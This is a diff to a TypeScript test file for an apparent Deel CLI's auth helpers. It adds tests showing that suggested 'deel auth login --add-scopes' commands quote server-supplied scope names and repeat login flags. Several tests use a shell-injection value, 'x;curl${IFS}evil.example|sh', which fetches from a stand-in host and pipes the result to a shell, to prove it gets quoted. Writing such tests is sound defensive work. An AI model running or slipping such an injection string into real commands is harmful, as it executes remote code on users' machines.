@@ -1,6 +1,6 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { resolveToken, requireToken, authFor, accessTokenClaims, accessTokenScope, addScopesCommand, heldScopes, maskToken, redactHeaders, baseUrlRefused } from "../src/core/auth.ts";
+import { resolveToken, requireToken, authFor, accessTokenClaims, accessTokenScope, addScopesCommand, heldScopes, maskToken, missingScopeNext, whereFlags, redactHeaders, baseUrlRefused } from "../src/core/auth.ts";
 import { resolveConfig } from "../src/core/config.ts";
 import { CliError } from "../src/core/errors.ts";
 import type { HttpResponse, Transport } from "../src/core/http.ts";
@@ -255,6 +255,25 @@ test("addScopesCommand quotes server-supplied scope names for the shell", () => 
   assert.equal(addScopesCommand(["people:read", "contracts:write"]), "deel auth login --add-scopes people:read,contracts:write");
   assert.equal(addScopesCommand(["x;curl${IFS}evil.example|sh", "a:read"]), "deel auth login --add-scopes 'x;curl${IFS}evil.example|sh,a:read'");
   assert.equal(addScopesCommand([]), "deel auth login --add-scopes <scope>");
+});
+
+test("missingScopeNext ends with the quoted command for a stored login, and asks for a login or token otherwise", () => {
+  const hostile = "x;curl${IFS}evil.example|sh";
+  assert.ok(missingScopeNext([hostile], { keepsScopes: true, scopesKnown: true }).endsWith(`run: deel auth login --add-scopes '${hostile}'`));
+  assert.ok(missingScopeNext([hostile], { keepsScopes: true, scopesKnown: false }).endsWith(`run: deel auth login --add-scopes '${hostile}'`));
+  assert.equal(missingScopeNext(["a:read", "b:read"]).startsWith("Use a login or token that holds a:read or b:read: "), true);
+  assert.doesNotMatch(missingScopeNext(["a\u001b]0;x:read"]), /[\u0000-\u0008\u000b-\u001f]/);
+});
+
+test("the missing-scope command repeats the flags that name the login, before --add-scopes", () => {
+  const where = whereFlags({ env: "demo", baseUrl: "https://api.example.test/rest", caCerts: ["/my certs/root.pem"] });
+  assert.deepEqual(where, ["--env demo", "--base-url https://api.example.test/rest", "--ca-cert '/my certs/root.pem'"]);
+  assert.equal(
+    missingScopeNext(["people:read"], { keepsScopes: true, scopesKnown: true, where }),
+    "To add a scope it needs (your other scopes stay), run: deel auth login --env demo --base-url https://api.example.test/rest --ca-cert '/my certs/root.pem' --add-scopes people:read",
+  );
+  assert.equal(addScopesCommand([], ["--env demo"]), "deel auth login --env demo --add-scopes <scope>");
+  assert.deepEqual(whereFlags({}), []);
 });
 
 test("heldScopes splits the claim on spaces and commas and drops empty items", () => {
